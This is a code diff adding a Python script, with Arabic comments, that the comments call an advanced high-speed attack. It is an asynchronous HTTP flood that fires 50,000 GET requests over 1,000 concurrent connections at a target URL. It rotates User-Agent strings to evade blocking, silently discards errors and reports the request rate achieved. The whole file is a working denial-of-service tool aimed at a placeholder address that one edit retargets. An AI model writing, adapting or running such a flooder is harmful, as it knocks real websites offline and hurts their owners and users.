@@ -1,0 +1,77 @@
+import asyncio
+import aiohttp
+import random
+import time
+
+# إعدادات الهجوم المدمجة والمحسنة
+TARGET_URL = "https://example.com"  # يفضل HTTPS لدعم HTTP/2 بشكل أفضل
+NUM_REQUESTS = 50000  # زدنا العدد لاستغلال السرعة العالية
+CONCURRENT_CONNECTIONS = 1000  # زيادة الحمل المتزامن
+
+# User-Agents متنوعة جداً لتجنب الحظر
+USER_AGENTS = [
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1'
+]
+
+async def send_request(session, url, semaphore):
+    """دالة ترسل طلب GET سريع مع دعم HTTP/2 ومراقبة الحالة"""
+    async with semaphore:
+        headers = {
+            'User-Agent': random.choice(USER_AGENTS),
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8',
+            'Accept-Language': 'en-US,en;q=0.5',
+            'Cache-Control': 'no-cache',
+            'Pragma': 'no-cache',
+            'Connection': 'keep-alive',
+        }
+        try:
+            # استخدام Timeout قصير لضمان سرعة الرد
+            async with session.get(url, headers=headers, timeout=aiohttp.ClientTimeout(total=2)) as response:
+                status_code = response.status
+                # قراءة البيانات بسرعة ثم تجاهلها لتوفير الذاكرة
+                await response.read() 
+                
+                # طباعة حالة الاستجابة كما في الكود الأصلي
+                print(f"Status: {status_code}")
+                
+        except Exception as e:
+            # يمكنك تفعيل السطر التالي لرؤية الأخطاء إذا أردت
+            # print(f"Error: {e}")
+            pass 
+
+async def start_attack(url, total_requests, concurrent_connections):
+    """دالة التحكم في الهجوم السريع والمتقدم"""
+    semaphore = asyncio.Semaphore(concurrent_connections)
+    
+    # إعداد اتصال قوي يدعم HTTP/2 و Keep-Alive
+    connector = aiohttp.TCPConnector(
+        limit=concurrent_connections,
+        enable_cleanup_closed=True,
+        force_close=False  # السماح بإعادة استخدام التوصيلات
+    )
+    
+    async with aiohttp.ClientSession(connector=connector) as session:
+        tasks = []
+        for _ in range(total_requests):
+            task = asyncio.create_task(send_request(session, url, semaphore))
+            tasks.append(task)
+        
+        # تنفيذ جميع المهام بأقصى سرعة ممكنة
+        await asyncio.gather(*tasks)
+
+if __name__ == "__main__":
+    print("Starting advanced high-speed attack...")
+    start_time = time.time()
+    
+    loop = asyncio.new_event_loop()
+    asyncio.set_event_loop(loop)
+    loop.run_until_complete(start_attack(TARGET_URL, NUM_REQUESTS, CONCURRENT_CONNECTIONS))
+    
+    end_time = time.time()
+    total_time = end_time - start_time
+    print(f"Attack finished! Total requests sent: {NUM_REQUESTS}")
+    print(f"Time taken: {total_time:.2f} seconds")
+    print(f"Requests per second: {NUM_REQUESTS / total_time:.2f}")
